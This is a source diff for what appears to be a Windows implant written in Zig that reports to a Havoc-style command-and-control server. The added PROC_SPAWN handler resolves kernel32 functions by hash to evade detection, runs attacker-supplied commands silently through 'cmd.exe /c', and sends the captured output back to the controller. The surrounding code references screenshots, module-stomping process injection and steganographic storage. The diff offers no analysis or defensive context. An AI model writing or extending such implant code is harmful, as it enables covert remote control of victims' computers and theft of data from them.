@@ -8,6 +8,7 @@ const injector = @import("injector.zig");
 const coff_loader = @import("coff_loader.zig");
 const crypto = @import("../storage/crypto.zig");
 const stegano = @import("../storage/stegano.zig");
+const havoc = @import("../network/havoc.zig");
 const dbg = common.dbg;
 
 pub const TaskId = enum(u8) {
@@ -62,6 +63,72 @@ pub fn DispatchTask(allocator: std.mem.Allocator, packet: TaskPacket) void {
                 dbg("Process listing failed: {any}", .{err});
             };
         },
+        .PROC_SPAWN => {
+            dbg("Executing Shell Command (Low-level): {s}", .{packet.args});
+
+            const pCreatePipe: defs.KERNEL32.CREATE_PIPE = @ptrCast(resolver.resolveAPI(defs.HASHES.H_KERNEL32, defs.HASHES.H_CREATEPIPE) orelse return);
+            const pSetHandleInfo: defs.KERNEL32.SET_HANDLE_INFO = @ptrCast(resolver.resolveAPI(defs.HASHES.H_KERNEL32, defs.HASHES.H_SETHANDLEINFORMATION) orelse return);
+            const pCreateProcessW: defs.KERNEL32.CREATE_PROCESS = @ptrCast(resolver.resolveAPI(defs.HASHES.H_KERNEL32, defs.HASHES.H_CREATEPROCESSW) orelse return);
+            const pReadFile: defs.KERNEL32.READ_FILE = @ptrCast(resolver.resolveAPI(defs.HASHES.H_KERNEL32, defs.HASHES.H_READFILE) orelse return);
+            const pCloseHandle: defs.KERNEL32.C_HANDLE = @ptrCast(resolver.resolveAPI(defs.HASHES.H_KERNEL32, defs.HASHES.H_CLOSEHANDLE) orelse return);
+
+            var h_read: ?common.HANDLE = null;
+            var h_write: ?common.HANDLE = null;
+
+            if (pCreatePipe(@ptrCast(&h_read), @ptrCast(&h_write), null, 0) == 0) {
+                dbg("Failed to create pipe", .{});
+                return;
+            }
+            defer if (h_read) |h| {
+                _ = pCloseHandle(h);
+            };
+
+            // Ensure the write handle is inherited
+            _ = pSetHandleInfo(h_write.?, defs.PROCESS.HANDLE_FLAG_INHERIT, defs.PROCESS.HANDLE_FLAG_INHERIT);
+
+            var si = std.mem.zeroes(defs.PROCESS.STARTUPINFOW);
+            si.cb = @sizeOf(defs.PROCESS.STARTUPINFOW);
+            si.hStdError = h_write;
+            si.hStdOutput = h_write;
+            si.dwFlags = defs.PROCESS.STARTF_USESTDHANDLES;
+
+            var pi = std.mem.zeroes(defs.PROCESS.PROCESS_INFORMATION);
+
+            // Format cmd line: "cmd.exe /c " + args
+            var cmd_buf: [1024]u16 = undefined;
+            const cmd_prefix = std.unicode.utf8ToUtf16LeStringLiteral("cmd.exe /c ");
+            std.mem.copyForwards(u16, &cmd_buf, cmd_prefix);
+            
+            var utf16_args: [512]u16 = undefined;
+            const args_len = std.unicode.utf8ToUtf16Le(utf16_args[0..], packet.args) catch 0;
+            std.mem.copyForwards(u16, cmd_buf[cmd_prefix.len..], utf16_args[0..args_len]);
+            cmd_buf[cmd_prefix.len + args_len] = 0;
+
+            if (pCreateProcessW(null, @ptrCast(&cmd_buf), null, null, true, defs.PROCESS.CREATE_NO_WINDOW, null, null, &si, &pi) == 0) {
+                dbg("Failed to create process", .{});
+                _ = pCloseHandle(h_write.?);
+                return;
+            }
+            _ = pCloseHandle(pi.hProcess.?);
+            _ = pCloseHandle(pi.hThread.?);
+            _ = pCloseHandle(h_write.?); // Close write end so ReadFile returns when process exits
+
+            var full_output = std.ArrayList(u8).empty;
+            defer full_output.deinit(allocator);
+
+            var buffer: [4096]u8 = undefined;
+            var bytes_read: u32 = 0;
+            while (pReadFile(h_read.?, &buffer, @sizeOf(@TypeOf(buffer)), &bytes_read, null) != 0 and bytes_read > 0) {
+                full_output.appendSlice(allocator, buffer[0..bytes_read]) catch |err| {
+                    dbg("Failed to append output: {any}", .{err});
+                    break;
+                };
+            }
+
+            havoc.reportTaskOutput(allocator, @intFromEnum(TaskId.PROC_SPAWN), full_output.items) catch |err| {
+                dbg("Failed to report task output: {any}", .{err});
+            };
+        },
         .PEX_SCREENSHOT => {
             spy.takeScreenshot() catch |err| {
                 dbg("Screen capture failed: {any}", .{err});
@@ -90,7 +157,7 @@ pub fn DispatchTask(allocator: std.mem.Allocator, packet: TaskPacket) void {
             if (packet.args.len >= 4) {
                 const target_pid = std.mem.readInt(u32, packet.args[0..4], .little);
                 const payload = packet.args[4..];
-                injector.moduleStomping(target_pid, payload) catch |err| {
+                injector.moduleStomping(target_pid, payload, null) catch |err| {
                     dbg("Module Stomping failed: {any}", .{err});
                 };
             } else {
